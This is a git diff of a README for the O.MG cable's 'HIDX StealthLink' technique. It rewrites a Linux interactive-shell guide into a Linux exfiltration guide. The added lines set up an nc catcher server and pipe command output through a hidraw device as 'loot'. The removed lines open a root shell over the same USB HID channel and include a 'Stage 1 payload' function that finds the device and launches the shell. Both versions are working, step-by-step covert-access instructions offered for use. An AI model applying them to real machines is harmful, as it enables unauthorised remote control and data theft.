@@ -1,18 +1,17 @@
-# HIDX StealthLink - Linux Interactive Shell
+# HIDX StealthLink - Linux Exfil
 
-- [HIDX StealthLink - Linux Interactive Shell](#hidx-stealthlink---linux-interactive-shell)
+- [HIDX StealthLink - Linux Exfil](#hidx-stealthlink---linux-exfil)
   - [1. Getting Started](#1-getting-started)
   - [2. Configure Catcher Server](#2-configure-catcher-server)
   - [3. Configure O.MG Device](#3-configure-omg-device)
     - [Configure HIDX](#configure-hidx)
     - [Configure WiFi](#configure-wifi)
   - [4. Testing on Target Host](#4-testing-on-target-host)
-  - [5. Connecting to the Shell](#5-connecting-to-the-shell)
-  - [6. Automating with a Stage 1 Payload](#6-automating-with-a-stage-1-payload)
+  - [5. Exfiltrating Loot on the Catcher](#5-exfiltrating-loot-on-the-catcher)
 
 ## 1. Getting Started
 What you will need:
-- A Linux "Catcher" server running `ncat`.
+- A Linux "Catcher" server running `nc`.
 - A Linux "Target" host.
 - A O.MG Elite Device running the the latest v3 Firmware.
 - A Wireless Network accessible to both the O.MG Device and Linux "Catcher" server.
@@ -20,24 +19,24 @@ What you will need:
 ![image](https://github.com/O-MG/O.MG-Firmware/assets/68128502/9a8e1360-07b7-4320-ac05-a4054022877f)
 
 ## 2. Configure Catcher Server
-- Please ensure that you have a Linux server with `ncat` installed, and connected to your network.
+- Please ensure that you have a Linux server with `nc` installed, and connected to your network.
   This will serve as our "Catcher" server.
   You will need to have a minimal understanding of Linux and the Terminal.
 - Please note the IP Address of your Linux server, as you will need this later in [Step 3]((#3-configure-omg-device)).
   You can get this via the command: 
   `ip addr list`
-- Verify that your Linux server has ncat installed, via the command: 
+- Verify that your Linux server has nc installed, via the command: 
   `nc --version`
-- If your Linux server does not yet have ncatinstalled, you may be able to install it via the command: 
+- If your Linux server does not yet have nc installed, you may be able to install it via the command: 
   `sudo apt install -y netcat-traditional`
   
-  (Note: If this does not work, please review how to install software on your choice of Linux distribution. Alternative package that can be installed on most distros is `ncat`, subsitute `nc` with `ncat` if that is needed.)
+  (Note: If this does not work, please review how to install software on your choice of Linux distribution. Alternative package that can be installed on most distros is `nc`, subsitute `nc` with `ncat` if that is needed.)
 - You may now start the server, via the command: 
   
   `nc -kvl 0.0.0.0 1234`
 - You should now see the following message to show the server has started: 
   
-  `Listening on 0.0.0.0:1234`
+  `Listening on 0.0.0.0 1234`
 - Later in Step 3, after the O.MG Device connects to your "Catcher" server, you should one of the two following messages:
   
   `Connection from 192.168.2.24:53856.`
@@ -103,49 +102,21 @@ If successful, this should result in something similar to the output below:
   ```
 Use this endpoint in the next step...
 
-- Launch the shell with the correct endpoint:
+-  Write data to the endpoint
   
 ```bash
- /bin/sh -i < /dev/hidraw3 > /dev/hidraw3 2>&1
+ls > /dev/hidraw3
 ```
 
-This will not return any messages if successful. Now, your Linux device has initiated a Remote Shell via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
+This will not return any messages if successful. 
 
 
-## 5. Connecting to the Shell
+## 5. Exfiltrating Loot on the Catcher
 Go back to the Linux "Catcher" server, and the terminal window.
 
 You should now see the following:
 ```bash
 Connection received on 192.168.2.24 53856
-#
+1.txt
+2.txt
 ```
-
-You can now enter a command within this Terminal window, and it will execute on the Linux target host.
-
-```bash
-# whoami
-root
-```
-
-## 6. Automating with a Stage 1 Payload
-
-WORK IN PROGRESS
- 
-We can turn the separate commands into a simple function expanded out for verbosity:
-
-```bash
-launchstshell(){
-	RSHELL="/bin/dash"
-	HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
-	if [ ! -z "$HIDDEV" ]; then
-		echo "launching shell on /dev/$HIDDEV"
-		$RSHELL -c "$RSHELL -i < /dev/$HIDDEV > /dev/$HIDDEV 2>&1"
-	else 
-		echo "Unable to launch shell, no known device"
-	fi
-}
-```
-
-This can then be taken to a payload.
-
